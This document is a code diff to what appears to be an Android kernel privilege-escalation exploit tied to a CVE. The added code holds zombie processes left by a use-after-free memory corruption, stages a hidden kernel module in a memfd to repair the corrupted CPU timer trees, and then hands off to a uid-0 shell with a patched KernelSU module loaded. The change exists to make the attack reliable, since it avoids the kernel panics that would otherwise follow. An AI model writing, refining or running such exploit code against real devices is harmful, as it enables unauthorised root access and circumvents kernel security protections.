@@ -110,6 +110,7 @@ extern const unsigned char bridge_kernelsu_next_start[], bridge_kernelsu_next_en
 extern const unsigned char bridge_resukisu_start[], bridge_resukisu_end[];
 extern const unsigned char bridge_kowsu_start[], bridge_kowsu_end[];
 extern const unsigned char bridge_sukisu_start[], bridge_sukisu_end[];
+extern const unsigned char tclean_start[], tclean_end[];
 
 struct ev {
     unsigned type;
@@ -149,6 +150,8 @@ static unsigned long long g_slide;
 /* Patched module image shared with the exec thread (created before fork). */
 static int g_ko_memfd = -1;
 static unsigned long long g_ko_memfd_size;
+static int g_tc_memfd = -1;
+static unsigned long long g_tc_memfd_size;
 /* Unpatched manager module, also captured before the plant, for a load probe. */
 static int g_stock_memfd = -1;
 static unsigned long long g_stock_memfd_size;
@@ -1024,6 +1027,81 @@ static void cgroup_detach(void)
              (int)me, (int)keeper);
     else
         logf("[!] cgroup detach failed: %s\n", out);
+}
+
+static int read_tc_param_int(const char *name, int *out)
+{
+    char path[128], buf[32];
+    int fd, n, val;
+
+    snprintf(path, sizeof(path), "/sys/module/a17tclean/parameters/%s", name);
+    fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd < 0)
+        return -1;
+    n = (int)read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0)
+        return -1;
+    buf[n] = 0;
+    if (sscanf(buf, "%d", &val) != 1)
+        return -1;
+    *out = val;
+    return 0;
+}
+
+/* Non-reaping WNOWAIT check for whether worker still has any unreaped zombies. */
+static int worker_has_zombie_children(void)
+{
+    siginfo_t si;
+
+    memset(&si, 0, sizeof(si));
+    if (waitid(P_ALL, 0, &si, WEXITED | WNOHANG | WNOWAIT) != 0)
+        return 0;
+    return si.si_pid != 0;
+}
+
+/*
+ * Reap held zombies only after the a17tclean kernel module (loaded by the
+ * escalated bridge child) has verified in kernel context that zero dirty CPU
+ * timerqueue rbtree roots remain on any zombie task or zombie-only signal.
+ * Once cleaned, posix_cpu_timers_exit()/posix_cpu_timers_exit_group() are no-ops
+ * on reap, so reaping is safe and worker/keeper can exit cleanly instead of
+ * parking forever (a parked holder was SIGKILLed by Android init during normal
+ * reboot shutdown and reaped dirty zombies into a kernel panic).
+ * Any verification failure leaves g_held > 0 so park_forever() still protects.
+ */
+static int a17_reap_cleaned_zombies(void)
+{
+    int rd = -1, reaped = 0, left;
+    long t0;
+
+    if (read_tc_param_int("remaining_dirty", &rd) != 0 || rd != 0) {
+        logf("[-] a17tclean remaining_dirty=%d unavailable/nonzero; keeping holders parked\n", rd);
+        return 0;
+    }
+    t0 = now_ms();
+    while (now_ms() - t0 < 5000L) {
+        int st;
+        pid_t p;
+
+        while ((p = waitpid(-1, &st, WNOHANG)) > 0)
+            reaped++;
+        if (!worker_has_zombie_children())
+            break;
+        usleep(50000);
+    }
+    left = worker_has_zombie_children();
+    rd = -1;
+    (void)read_tc_param_int("remaining_dirty", &rd);
+    if (rd == 0 && !left) {
+        logf("[a17clean] reaped %d clean zombies; remaining_dirty=0 and no zombie children left, clean exit\n",
+             reaped);
+        g_held = 0;
+        return 1;
+    }
+    logf("[-] a17clean post-clean reap incomplete (reaped=%d remaining_dirty=%d left=%d); keeping holders parked\n",
+         reaped, rd, left);
+    return 0;
 }
 
 static void park_forever(const char *why)
@@ -2236,9 +2314,12 @@ static void run_plant(unsigned long long target, int kind, int tag,
     }
 
     usleep(1000);
-    int st = 0;
-    waitpid(T, &st, 0);
-    logf("[+] plant%d reaped status=%#x\n", tag, st);
+    /* Reaping a burst-hit zombie here would run posix_cpu_timers_exit on its
+     * rbtree whose k_itimer nodes were already freed/reallocated. Hold the
+     * zombie (worker stays alive as parent) until the post-bridge a17tclean
+     * module empties every dirty zombie tqhead root in kernel context. */
+    hold_zombie();
+    logf("[+] plant%d write landed; holding zombie for kernel rbtree cleanup\n", tag);
     if (diag_wait_reap) {
         unsigned long long reap_ts = now_ns();
 
@@ -2257,13 +2338,13 @@ static void run_plant(unsigned long long target, int kind, int tag,
 /* Environment for the re-exec'd child (launcher) and the uid-0 shell. */
 static char **cve_child_env(void)
 {
-    static char *ep[15];
-    static char buf[13][512];
+    static char *ep[16];
+    static char buf[14][512];
     static const char *names[] = {
         "CVE_SO", "CVE_ROOT_SCRIPT", "CVE_KSU_MODE", "CVE_KSU_KO",
         "CVE_KSU_PATCHED", "CVE_KSU_SYMS", "CVE_KREL", "CVE_KSUD",
         "CVE_KSU_FD", "CVE_KSU_MEMFD", "CVE_KSU_STOCK_MEMFD",
-        "CVE_KSU_LOG_FD", "CVE_KSU_MANAGER_APPID"
+        "CVE_KSU_LOG_FD", "CVE_KSU_MANAGER_APPID", "CVE_TCLEAN_MEMFD"
     };
     int n = 0, b = 0;
 
@@ -2474,6 +2555,41 @@ static int ksu_prepare_module(void)
         return -1;
     }
     g_ko_memfd_size = (unsigned long long)size;
+
+    /* Also stage the A17-only zombie CPU timerqueue cleanup module into its own
+     * pre-fork memfd (fd >= 5, non-CLOEXEC). Non-fatal to the bridge: if absent,
+     * post-bridge reaping is refused and holders park as before. */
+    {
+        size_t tsize = (size_t)((uintptr_t)tclean_end - (uintptr_t)tclean_start);
+        size_t toff = 0;
+        int ok = (tsize >= 4096 && tsize < (4u << 20) &&
+                  tclean_start[0] == 0x7f && tclean_start[1] == 'E' &&
+                  tclean_start[2] == 'L' && tclean_start[3] == 'F');
+
+        g_tc_memfd = ok ? ko_memfd_create() : -1;
+        while (ok && toff < tsize) {
+            ssize_t w = pwrite(g_tc_memfd, tclean_start + toff, tsize - toff, (off_t)toff);
+
+            if (w < 0 && errno == EINTR)
+                continue;
+            if (w <= 0)
+                ok = 0;
+            else
+                toff += (size_t)w;
+        }
+        if (ok && ftruncate(g_tc_memfd, (off_t)tsize) != 0)
+            ok = 0;
+        if (!ok) {
+            if (g_tc_memfd >= 0)
+                close(g_tc_memfd);
+            g_tc_memfd = -1;
+            g_tc_memfd_size = 0;
+            logf("[!] a17tclean memfd staging failed; post-bridge zombie cleanup disabled\n");
+        } else {
+            g_tc_memfd_size = (unsigned long long)tsize;
+            logf("[a17clean] staged a17tclean.ko memfd=%d size=%zu\n", g_tc_memfd, tsize);
+        }
+    }
     unsetenv("CVE_KSU_PATCHED");
     unsetenv("CVE_KSU_FD");
     unsetenv("CVE_KSU_STOCK_MEMFD");
@@ -2510,6 +2626,10 @@ static void evict_exec_pass_ko(void)
         if (setenv("CVE_KSU_MEMFD", nbuf, 1) == 0)
             logf("[+] evict: memfd=%d (%llu bytes) handed to child\n",
                  g_ko_memfd, g_ko_memfd_size);
+    }
+    if (g_tc_memfd >= 0) {
+        snprintf(nbuf, sizeof(nbuf), "%d", g_tc_memfd);
+        (void)setenv("CVE_TCLEAN_MEMFD", nbuf, 1);
     }
     if (!ko || !*ko)
         return;
@@ -3883,6 +4003,10 @@ static int cve98260_worker_main(int argc, char **argv)
             close(g_ko_memfd);
             g_ko_memfd = -1;
         }
+        if (g_tc_memfd >= 0) {
+            close(g_tc_memfd);
+            g_tc_memfd = -1;
+        }
         if (rn != (ssize_t)sizeof(rep) || rep.magic != CHILD_MAGIC ||
             rep.ksu_ret != 0) {
             logf("[-] loader failed stage=%d ret=%d errno=%d fd=%d "
@@ -3909,6 +4033,8 @@ static int cve98260_worker_main(int argc, char **argv)
         logf("[rmgu] bridge module load confirmed (report stage=%d ret=%d)\n",
                rep.stage, rep.ksu_ret);
 
+        if (g_held)
+            a17_reap_cleaned_zombies();
         if (g_held)
             cgroup_detach();
         {
